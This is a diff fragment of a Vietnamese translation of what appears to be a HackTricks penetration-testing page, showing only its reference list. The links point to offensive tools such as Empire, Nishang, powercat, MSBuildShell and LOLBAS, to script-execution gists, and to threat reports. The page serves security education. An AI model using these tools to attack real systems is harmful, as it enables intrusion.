+- [6] [Check Point Research – Sau bức màn Pure: Từ RAT đến trình dựng rồi đến lập trình viên](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [7] [calc.hta – Ví dụ thực thi ngược HTA (gist của Arno0x)](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
+- [8] [scriptlet.sct – Ví dụ scriptlet dùng mshta/rundll32 (gist của Arno0x)](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
+- [9] [regsvr32.sct – Ví dụ scriptlet dùng Regsvr32 (gist của Arno0x)](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
+- [10] [wmic.xsl – Ví dụ biểu định kiểu XSL của WMIC (gist của Arno0x)](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
+- [11] [Mã thông báo truy cập – Ứng dụng Win32 (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
 - [12] [Sudo cho Windows (Microsoft Learn)](https://learn.microsoft.com/en-us/windows/advanced-settings/sudo/)
 - [13] [LOLBAS](https://lolbas-project.github.io/)
 - [14] [GTFOBins](https://gtfobins.github.io/)
 - [15] [sbd | Công cụ Kali Linux](https://www.kali.org/tools/sbd/)
 - [16] [MSBuildShell](https://github.com/Cn33liz/MSBuildShell)
-- [17] [Tùy chọn trình biên dịch – các quy tắc về tính năng ngôn ngữ (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
-- [18] [Tùy chọn trình biên dịch – các tùy chọn đầu ra (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
+- [17] [Tùy chọn trình biên dịch – quy tắc tính năng ngôn ngữ (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
+- [18] [Tùy chọn trình biên dịch – tùy chọn đầu ra (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
 - [19] [Nishang](https://github.com/samratashok/nishang)
 - [20] [Invoke-WebRequest (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/Microsoft.PowerShell.Utility/Invoke-WebRequest?view=powershell-5.1)
 - [21] [Invoke-Expression (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-expression?view=powershell-7.5)
 - [22] [powercat](https://github.com/besimorhino/powercat)
-- [23] [Empire (kho lưu trữ đã được lưu trữ)](https://github.com/EmpireProject/Empire)
+- [23] [Empire (kho lưu trữ đã lưu trữ)](https://github.com/EmpireProject/Empire)
 - [24] [Unicorn](https://github.com/trustedsec/unicorn)
 - [25] [WinPwn](https://github.com/SecureThisShit/WinPwn)
-- [26] [Wiki của Empire](https://bc-security.gitbook.io/empire-wiki/)
-- [27] [multi_generate_agent | Wiki của Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
+- [26] [Wiki Empire](https://bc-security.gitbook.io/empire-wiki/)
+- [27] [multi_generate_agent | Wiki Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - Chiến dịch Blinder Tunnel nhắm vào cơ sở hạ tầng Iraq](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - Phần tử UsingTask (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - Viết tác vụ cho MSBuild](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs - Bên trong chuỗi mới của PavinLoader](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
